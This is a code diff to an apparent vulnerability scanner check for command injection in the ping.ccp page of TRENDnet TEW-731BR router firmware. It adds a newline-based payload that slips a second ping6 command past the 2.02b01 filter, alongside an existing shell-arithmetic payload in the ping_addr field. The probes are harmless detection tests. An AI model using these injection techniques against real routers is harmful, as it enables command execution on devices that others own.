@@ -34,10 +34,11 @@ var ccpServer = regexp.MustCompile(`^(jjhttpd)\b`)
 // The probe's address is arithmetic whose result is 1, so that ping6 gets
 // ::1, the router itself, and the page then says the ping succeeded; with
 // arithmetic for 2, an address nothing has, it says it failed. Only a shell
-// works either out.
+// works either out. 2.02b01 refuses "$" and the other characters of the
+// first releases' exploits but not a newline, after which a second ping6
+// runs: the same is then shown with that.
 //
-// Validated on the TEW-731BR 2.01b01, and 2.02b01 (fixed), in
-// test/labs/firmware. D-Link's haven't been tried: their programs don't
+// Validated on the TEW-731BR 2.01b01 and 2.02b01 in test/labs/firmware. D-Link's haven't been tried: their programs don't
 // start without the hardware.
 type Trendnet struct{}
 
@@ -63,28 +64,52 @@ func (Trendnet) Run(ctx context.Context, env *engine.Env) error {
 		return nil
 	}
 	u := env.Target.Scheme + "://" + env.Target.Host + "/ping.ccp"
-	var shown *finding.Evidence
-	var payload string
-	for range 2 { // twice, with other numbers
-		n := inject.Number(100000, 499999)
-		addr := func(sum int) string { return "::$((" + strconv.Itoa(n+sum) + "-" + strconv.Itoa(n) + "))" }
-		if ex := ccpPing(ctx, env, u, addr(2)); ex == nil || !bytes.Contains(ex.Body, []byte(ccpFail)) {
-			return nil
-		}
-		payload = addr(1)
-		ex := ccpPing(ctx, env, u, payload)
-		if ex == nil || !bytes.Contains(ex.Body, []byte(ccpSuccess)) {
-			return nil
+	for _, way := range ccpWays {
+		ex, payload := ccpShown(ctx, env, u, way.addr)
+		if ex == nil {
+			continue
 		}
 		ev := ex.Evidence()
-		shown = &ev
+		ev.Payload, ev.Highlight = "ccp_act=ping_v6&ping_addr="+payload, ccpSuccess
+		ev.Data = map[string]string{"shown": way.shown}
+		env.Emit(finding.Finding{RuleID: ruleCCPPing, Confidence: finding.ConfidenceCertain,
+			Location: finding.Location{URL: u, Method: http.MethodPost, Parameter: "ping_addr", ParameterIn: "body"}, Evidence: ev})
+		return nil
 	}
-	shown.Payload, shown.Highlight = "ccp_act=ping_v6&ping_addr="+payload, ccpSuccess
-	shown.Data = map[string]string{"shown": "given arithmetic for an address, the page pinged ::1, the router itself, and succeeded; " +
-		"arithmetic for ::2 failed. Twice, with other numbers: a shell worked them out"}
-	env.Emit(finding.Finding{RuleID: ruleCCPPing, Confidence: finding.ConfidenceCertain,
-		Location: finding.Location{URL: u, Method: http.MethodPost, Parameter: "ping_addr", ParameterIn: "body"}, Evidence: *shown})
 	return nil
+}
+
+// ccpWays are ways to have the shell ping ::<last>.
+var ccpWays = []struct {
+	addr  func(last int) string
+	shown string
+}{
+	{func(last int) string {
+		n := inject.Number(100000, 499999)
+		return "::$((" + strconv.Itoa(n+last) + "-" + strconv.Itoa(n) + "))"
+	}, "given arithmetic for an address, the page pinged ::1, the router itself, and succeeded; " +
+		"arithmetic for ::2 failed. Twice, with other numbers: a shell worked them out"},
+	{func(last int) string { return "::2\nping6 -c 1 ::" + strconv.Itoa(last) },
+		"given ::2, an address nothing has, then a newline and a second ping6 command for ::1, the router itself, the page " +
+			"said the ping succeeded; with ::2 in the second command too, it failed. Twice: a shell ran the second line. " +
+			"This release refuses the characters of the first exploits, but not a newline"},
+}
+
+// ccpShown returns the answer that shows the address's command ran, and the
+// address: a ping of ::1 that succeeds after one of ::2 failed, twice.
+func ccpShown(ctx context.Context, env *engine.Env, u string, addr func(last int) string) (*httpx.Exchange, string) {
+	var ex *httpx.Exchange
+	var payload string
+	for range 2 {
+		if ex = ccpPing(ctx, env, u, addr(2)); ex == nil || !bytes.Contains(ex.Body, []byte(ccpFail)) {
+			return nil, ""
+		}
+		payload = addr(1)
+		if ex = ccpPing(ctx, env, u, payload); ex == nil || !bytes.Contains(ex.Body, []byte(ccpSuccess)) {
+			return nil, ""
+		}
+	}
+	return ex, payload
 }
 
 const (
